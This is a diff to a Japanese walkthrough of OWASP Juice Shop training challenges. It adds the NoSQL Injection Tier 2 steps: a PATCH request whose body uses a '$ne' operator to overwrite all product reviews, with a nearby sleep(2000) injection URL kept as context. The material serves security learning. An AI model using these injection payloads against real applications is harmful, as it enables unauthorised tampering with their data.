@@ -520,7 +520,17 @@ https://[juice shop path]/rest/product/sleep(2000)/reviews
 ```
 
 ### 32.NoSQL Injection Tier 2
+ログイン状態となり、レビューページへ  
+適当なレビューを送信し、ネットワークタブ->ヘッダーから編集して再送信  
+```
+メソッド -> PATCH
+URL -> https://[juice shop path]/rest/product/reviews
+ボディ -> {"id":{"$ne":-1},"message":"NoSQL Injection!"}
+Content-Length -> ボディの文字数となるように（上記の場合、46）
+```
 
+送信し、対象の商品のレビュー内容が全てNoSQL Injection!となる  
+達成
 
 ### 33.Retrieve Blueprint
 
